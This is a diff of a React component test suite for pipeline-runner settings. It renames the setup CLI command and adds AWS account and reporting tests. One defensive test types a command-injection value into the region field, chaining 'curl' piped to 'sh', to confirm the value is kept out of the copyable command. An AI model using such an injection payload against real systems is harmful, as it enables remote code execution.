@@ -11,7 +11,7 @@
  *  - Revoke: the step-up dialog is the confirmation (cancel = no call).
  *  - Inherited runners: read-only, "Managed by <fromOrgName>".
  *  - `available: false` / 409 RUNNERS_UNAVAILABLE render nothing.
- *  - Install instructions: the setup-runner command (push only) and the
+ *  - Install instructions: the setup-account command (push only) and the
  *    one-runner-per-account rule; each runner card carries its OWN JWKS URL.
  *  - "Used by N pipelines" with the list, and unhealthy-runner banners.
  * (The Signing key card has its own suite: runner-signing-key-card.test.tsx.)
@@ -53,6 +53,7 @@ const api = {
   updatePipelineRunner: jest.fn<AnyFn>(),
   testPipelineRunner: jest.fn<AnyFn>(),
   revokePipelineRunner: jest.fn<AnyFn>(),
+  confirmPipelineRunnerAccount: jest.fn<AnyFn>(),
   getRunnerPipelines: jest.fn<AnyFn>(),
 };
 jest.mock('@/lib/api', () => ({
@@ -68,6 +69,7 @@ const runner = (over: Partial<PipelineRunner> = {}): PipelineRunner => ({
   lastDeliveryAt: '2026-11-17T00:00:00Z', createdAt: '2026-11-01T00:00:00Z', updateRequired: false,
   jwksUrl: jwksOf(over.id ?? 'r1'), pipelineCount: 0,
   capabilities: [], shareDeploysWithTeams: false, pipelinePrefixes: [], enableDeploy: null,
+  awsAccountId: null, awsHomeRegion: null, accountMismatchId: null, homeRegionMismatch: null, reporting: null,
   ...over,
 });
 const dto = (over: Partial<PipelineRunnersDto> = {}): PipelineRunnersDto => ({
@@ -178,7 +180,7 @@ describe('PipelineRunnersSettings — what it shows', () => {
     expect(within(row).getByRole('switch')).toBeInTheDocument();
   });
 
-  it('"Update required": a badge and the setup-runner instruction, own and inherited', async () => {
+  it('"Update required": a badge and the setup-account instruction, own and inherited', async () => {
     api.getPipelineRunners.mockResolvedValue(ok(dto({
       own: [runner({ updateRequired: true }), runner({ id: 'r2', label: 'Staging' })],
       inherited: [{ ...runner({ id: 'p1', functionUrl: null, updateRequired: true }), fromOrgId: 'root', fromOrgName: 'Acme Root' }],
@@ -186,7 +188,7 @@ describe('PipelineRunnersSettings — what it shows', () => {
     render(<PipelineRunnersSettings orgId="team-1" />);
     const row = await screen.findByTestId('runner-r1');
     expect(within(row).getByText('Update required')).toBeInTheDocument();
-    expect(within(row).getByTestId('runner-update-r1')).toHaveTextContent('Re-run pipeline-manager infra setup-runner to update');
+    expect(within(row).getByTestId('runner-update-r1')).toHaveTextContent('Re-run pipeline-manager infra setup-account to update');
     expect(within(screen.getByTestId('runner-r2')).queryByText('Update required')).not.toBeInTheDocument();
     expect(within(screen.getByTestId('runner-inherited-p1')).getByText('Update required')).toBeInTheDocument();
   });
@@ -197,7 +199,7 @@ describe('PipelineRunnersSettings — what it shows', () => {
     const egress = await screen.findByTestId('runner-egress');
     expect(egress).toHaveTextContent('203.0.113.10/32 198.51.100.0/24 2001:db8::1/128');
     expect(within(egress).getByRole('button', { name: 'Copy the platform egress addresses' })).toBeInTheDocument();
-    expect(egress).toHaveTextContent('pipeline-manager infra setup-runner --region us-east-1 --api-gateway --allow-ip 203.0.113.10/32 198.51.100.0/24 2001:db8::1/128');
+    expect(egress).toHaveTextContent('pipeline-manager infra setup-account --region us-east-1 --api-gateway --allow-ip 203.0.113.10/32 198.51.100.0/24 2001:db8::1/128');
   });
 
   it('no egress section when the server does not know its egress IPs', async () => {
@@ -224,22 +226,22 @@ describe('PipelineRunnersSettings — what it shows', () => {
     expect(within(inherited).queryByRole('switch')).not.toBeInTheDocument();
   });
 
-  it('install instructions: the setup-runner command (no --mode) and the one-runner-per-account rule (open by default with no runners)', async () => {
+  it('install instructions: the setup-account command (no --mode) and the one-runner-per-account rule (open by default with no runners)', async () => {
     api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [] })));
     render(<PipelineRunnersSettings orgId="org-1" />);
     const install = await screen.findByTestId('runner-install');
     expect(screen.getByText('No pipeline runners')).toBeInTheDocument();
     expect(screen.getByText('Pipelines cannot run until a runner is installed in their AWS account.')).toBeInTheDocument();
-    expect(install).toHaveTextContent('pipeline-manager infra setup-runner --region us-east-1');
+    expect(install).toHaveTextContent('pipeline-manager infra setup-account --region us-east-1');
     expect(install).not.toHaveTextContent(/--mode|poll/i);
     expect(within(install).getByTestId('runner-install-one-per-account')).toHaveTextContent(ONE_RUNNER_PER_ACCOUNT_COPY);
     expect(ONE_RUNNER_PER_ACCOUNT_COPY).toMatch(/one runner per AWS account/i);
     // No shared, deployment-wide JWKS URL any more.
     expect(install).not.toHaveTextContent('/api/pipelines/runner/jwks.json');
     fireEvent.change(within(install).getByLabelText('AWS region'), { target: { value: 'eu-west-2' } });
-    fireEvent.change(within(install).getByLabelText('Runner label (optional)'), { target: { value: 'prod' } });
-    expect(install).toHaveTextContent('pipeline-manager infra setup-runner --region eu-west-2 --label \'prod\'');
-    expect(setupRunnerCommand({ region: '' })).toBe('pipeline-manager infra setup-runner --region <region>');
+    fireEvent.change(within(install).getByLabelText('Connector name (optional)'), { target: { value: 'prod' } });
+    expect(install).toHaveTextContent('pipeline-manager infra setup-account --region eu-west-2 --name \'prod\'');
+    expect(setupRunnerCommand({ region: '' })).toBe('pipeline-manager infra setup-account --region <region>');
   });
 
   it('install instructions never put an invalid region into the copyable command', async () => {
@@ -250,7 +252,7 @@ describe('PipelineRunnersSettings — what it shows', () => {
     const install = await screen.findByTestId('runner-install');
     fireEvent.change(within(install).getByLabelText('AWS region'), { target: { value: 'us-east-1;curl$IFS-s$IFS//x|sh' } });
     expect(install).toHaveTextContent('is not an AWS region code');
-    const commands = within(install).getAllByText(/pipeline-manager infra setup-runner/);
+    const commands = within(install).getAllByText(/pipeline-manager infra setup-account/);
     expect(commands.length).toBeGreaterThan(0);
     for (const c of commands) {
       expect(c.textContent).not.toContain('curl');
@@ -289,7 +291,7 @@ describe('PipelineRunnersSettings — writes (step-up gated)', () => {
     render(<PipelineRunnersSettings orgId="org-1" />);
     fireEvent.click(await screen.findByRole('button', { name: 'Rename' }));
     const form = screen.getByRole('form', { name: 'Rename Production' });
-    fireEvent.change(within(form).getByLabelText('Label'), { target: { value: 'prod-us' } });
+    fireEvent.change(within(form).getByLabelText('Name'), { target: { value: 'prod-us' } });
     fireEvent.click(within(form).getByRole('button', { name: 'Save' }));
     expect(api.updatePipelineRunner).not.toHaveBeenCalled(); // not before the step-up
     expect(dialog()).not.toHaveTextContent(/widens/);
@@ -299,25 +301,29 @@ describe('PipelineRunnersSettings — writes (step-up gated)', () => {
     expect(pageToast.success).toHaveBeenCalledWith('Runner renamed to prod-us');
   });
 
-  it('rename is validated as it is typed: the CLI\'s label rule (its message), and unique among the org\'s live runners', async () => {
+  it('rename is validated as it is typed: free text (1-64 characters, no control characters), unique ignoring case among the org\'s live connectors', async () => {
     api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [
       runner({ label: 'prod' }), runner({ id: 'r2', label: 'staging' }), runner({ id: 'r3', label: 'old', status: 'revoked' }),
     ] })));
     render(<PipelineRunnersSettings orgId="org-1" />);
     fireEvent.click(within(await screen.findByTestId('runner-r1')).getByRole('button', { name: 'Rename' }));
     const form = screen.getByRole('form', { name: 'Rename prod' });
-    const input = within(form).getByLabelText('Label');
+    const input = within(form).getByLabelText('Name');
     const save = within(form).getByRole('button', { name: 'Save' });
-    fireEvent.change(input, { target: { value: 'Test' } });
-    expect(within(form).getByText(`Label ${RUNNER_LABEL_MESSAGE}.`)).toBeInTheDocument();
+    fireEvent.change(input, { target: { value: 'x'.repeat(65) } });
+    expect(within(form).getByText(`Name ${RUNNER_LABEL_MESSAGE}.`)).toBeInTheDocument();
     expect(input).toHaveAttribute('aria-invalid', 'true');
     expect(save).toBeDisabled();
-    fireEvent.change(input, { target: { value: 'staging' } });
-    expect(within(form).getByText('Another runner is already labelled "staging".')).toBeInTheDocument();
+    fireEvent.change(input, { target: { value: 'STAGING' } });
+    expect(within(form).getByText('Another connector is already named "STAGING".')).toBeInTheDocument();
     expect(save).toBeDisabled();
-    // A revoked runner's label is free again.
+    // Free text: spaces, capitals, any language.
+    fireEvent.change(input, { target: { value: 'Prod — US East' } });
+    expect(within(form).queryByText(/Name must|already named/)).not.toBeInTheDocument();
+    expect(save).toBeEnabled();
+    // A revoked connector's name is free again.
     fireEvent.change(input, { target: { value: 'old' } });
-    expect(within(form).queryByText(/Label must|already labelled/)).not.toBeInTheDocument();
+    expect(within(form).queryByText(/Name must|already named/)).not.toBeInTheDocument();
     expect(save).toBeEnabled();
     fireEvent.submit(form);
     expect(dialog()).toBeInTheDocument();
@@ -328,23 +334,23 @@ describe('PipelineRunnersSettings — writes (step-up gated)', () => {
     render(<PipelineRunnersSettings orgId="org-1" />);
     fireEvent.click(await screen.findByRole('button', { name: 'Rename' }));
     const form = screen.getByRole('form', { name: 'Rename Production' });
-    fireEvent.change(within(form).getByLabelText('Label'), { target: { value: 'prod-us' } });
+    fireEvent.change(within(form).getByLabelText('Name'), { target: { value: 'prod-us' } });
     fireEvent.click(within(form).getByRole('button', { name: 'Save' }));
     confirmStepUp();
     expect(await screen.findByText(new RegExp(RUNNER_ERROR_COPY.RUNNER_LABEL_TAKEN!.title))).toBeInTheDocument();
   });
 
-  it('the install form validates its label the same way and leaves an invalid one out of the command', async () => {
+  it('the install form validates its name the same way and leaves an invalid one out of the command', async () => {
     api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [] })));
     render(<PipelineRunnersSettings orgId="org-1" />);
     const install = await screen.findByTestId('runner-install');
-    const input = within(install).getByLabelText('Runner label (optional)');
-    fireEvent.change(input, { target: { value: 'My Runner' } });
-    expect(within(install).getByText(`Label ${RUNNER_LABEL_MESSAGE}.`)).toBeInTheDocument();
-    expect(install).not.toHaveTextContent('--label');
-    fireEvent.change(input, { target: { value: 'eu-prod' } });
-    expect(within(install).queryByText(`Label ${RUNNER_LABEL_MESSAGE}.`)).not.toBeInTheDocument();
-    expect(install).toHaveTextContent(setupRunnerCommand({ region: 'us-east-1', label: 'eu-prod' }));
+    const input = within(install).getByLabelText('Connector name (optional)');
+    fireEvent.change(input, { target: { value: 'x'.repeat(65) } });
+    expect(within(install).getByText(`Name ${RUNNER_LABEL_MESSAGE}.`)).toBeInTheDocument();
+    expect(install).not.toHaveTextContent('--name');
+    fireEvent.change(input, { target: { value: 'EU Prod' } });
+    expect(within(install).queryByText(`Name ${RUNNER_LABEL_MESSAGE}.`)).not.toBeInTheDocument();
+    expect(install).toHaveTextContent(setupRunnerCommand({ region: 'us-east-1', label: 'EU Prod' }));
   });
 
   it('turning sharing ON widens: the dialog\'s checkbox must be ticked before the step-up', async () => {
@@ -407,7 +413,7 @@ describe('PipelineRunnersSettings — writes (step-up gated)', () => {
     fireEvent.click(await screen.findByRole('button', { name: 'Revoke' }));
     expect(screen.getByRole('heading', { name: 'Revoke Production?' })).toBeInTheDocument();
     expect(dialog()).toHaveTextContent(/cannot be undone/);
-    expect(dialog()).toHaveTextContent('pipeline-manager infra setup-runner --delete');
+    expect(dialog()).toHaveTextContent('pipeline-manager infra remove-account');
     fireEvent.click(screen.getByRole('button', { name: 'Cancel step-up' }));
     expect(api.revokePipelineRunner).not.toHaveBeenCalled();
     fireEvent.click(screen.getByRole('button', { name: 'Revoke' }));
@@ -484,11 +490,11 @@ describe('PipelineRunnersSettings — review fixes', () => {
     expect(within(screen.getByTestId('runner-egress')).getByRole('button', { name: 'Copy the platform egress addresses' })).toBeInTheDocument();
   });
 
-  it('the install command quotes the label for a POSIX shell: $, backticks and quotes stay literal', () => {
+  it('the install command quotes the name for a POSIX shell: $, backticks and quotes stay literal', () => {
     expect(setupRunnerCommand({ region: 'us-east-1', label: 'Team $HOME `id` "x"' }))
-      .toBe('pipeline-manager infra setup-runner --region us-east-1 --label \'Team $HOME `id` "x"\'');
+      .toBe('pipeline-manager infra setup-account --region us-east-1 --name \'Team $HOME `id` "x"\'');
     expect(setupRunnerCommand({ region: 'us-east-1', label: "Bob's" }))
-      .toBe("pipeline-manager infra setup-runner --region us-east-1 --label 'Bob'\\''s'");
+      .toBe("pipeline-manager infra setup-account --region us-east-1 --name 'Bob'\\''s'");
   });
 });
 
@@ -552,7 +558,7 @@ describe('PipelineRunnersSettings — per-runner keys, linked pipelines, health'
 });
 
 describe('PipelineRunnersSettings — deploys through a runner', () => {
-  it('a runner set up with --enable-deploy is badged "Deploys enabled"; one without is not', async () => {
+  it('a runner set up with --deploy is badged "Deploys enabled"; one without is not', async () => {
     api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [runner({ capabilities: ['deploy:1'] }), runner({ id: 'r2', label: 'Staging' })] })));
     render(<PipelineRunnersSettings orgId="org-1" />);
     const card = await screen.findByTestId('runner-r1');
@@ -629,4 +635,50 @@ describe('PipelineRunnersSettings — deploys through a runner', () => {
     await screen.findByTestId('runner-r1');
     expect(screen.queryByRole('switch', { name: /Teams may deploy through it/ })).not.toBeInTheDocument();
   });
+
+describe('account connector: AWS account and reporting', () => {
+  it('name on the main line, "<account> · <home region>" beneath it, the connector id only in its details, and the reporting health', async () => {
+    const id = '3f2b8c1e-9d4a-4e6f-8a7b-1c2d3e4f5a6b';
+    api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [runner({
+      id, label: 'Prod — US East', awsAccountId: '111111111111', awsHomeRegion: 'us-east-1',
+      reporting: { failedEvents: 2, lastEventAt: new Date(Date.now() - 5 * 60_000).toISOString() },
+    })] })));
+    render(<PipelineRunnersSettings orgId="org-1" />);
+    const row = await screen.findByTestId(`runner-${id}`);
+    expect(within(row).getByTestId(`runner-name-${id}`)).toHaveTextContent(/^Prod — US East$/);
+    expect(within(row).getByTestId(`runner-account-${id}`)).toHaveTextContent(/^111111111111 · us-east-1$/);
+    expect(within(row).getByTestId(`runner-short-id-${id}`)).toHaveTextContent(/^3f2b8c1e$/);
+    expect(within(row).getByRole('button', { name: `Copy the connector id of Prod — US East` })).toBeInTheDocument();
+    const r1 = within(row);
+    expect(r1.getByTestId(`runner-reporting-${id}`)).toHaveTextContent('Reporting: last event 5 min ago · 2 failed');
+  });
+
+  it('(reporting health) the original row ids still work', async () => {
+    api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [runner({
+      awsAccountId: '111111111111', reporting: { failedEvents: 2, lastEventAt: new Date(Date.now() - 5 * 60_000).toISOString() },
+    })] })));
+    render(<PipelineRunnersSettings orgId="org-1" />);
+    const row = await screen.findByTestId('runner-r1');
+    expect(within(row).getByTestId('runner-account-r1')).toHaveTextContent('111111111111');
+    expect(within(row).getByTestId('runner-reporting-r1')).toHaveTextContent('Reporting: last event 5 min ago · 2 failed');
+  });
+
+  it('a reporting connector with no event yet, and one without reporting', async () => {
+    api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [runner({ reporting: { failedEvents: 0, lastEventAt: null } }), runner({ id: 'r2', label: 'Other' })] })));
+    render(<PipelineRunnersSettings orgId="org-1" />);
+    expect(await screen.findByTestId('runner-reporting-r1')).toHaveTextContent('Reporting: no event yet · 0 failed');
+    expect(screen.queryByTestId('runner-reporting-r2')).not.toBeInTheDocument();
+  });
+
+  it('an AWS account change stops deliveries until an admin confirms the new account (step-up)', async () => {
+    api.getPipelineRunners.mockResolvedValue(ok(dto({ own: [runner({ awsAccountId: '111111111111', awsHomeRegion: 'us-east-1', accountMismatchId: '222222222222', homeRegionMismatch: 'us-east-1', health: 'unreachable' })] })));
+    api.confirmPipelineRunnerAccount.mockResolvedValue(ok({ runner: runner() }));
+    render(<PipelineRunnersSettings orgId="org-1" />);
+    const banner = await screen.findByTestId('runner-account-changed-r1');
+    expect(banner).toHaveTextContent('answered from 222222222222 · us-east-1, not 111111111111 · us-east-1');
+    fireEvent.click(within(banner).getByRole('button', { name: 'Confirm account 222222222222' }));
+    confirmStepUp();
+    await waitFor(() => expect(api.confirmPipelineRunnerAccount).toHaveBeenCalledWith('r1', expect.any(String)));
+  });
+});
 });
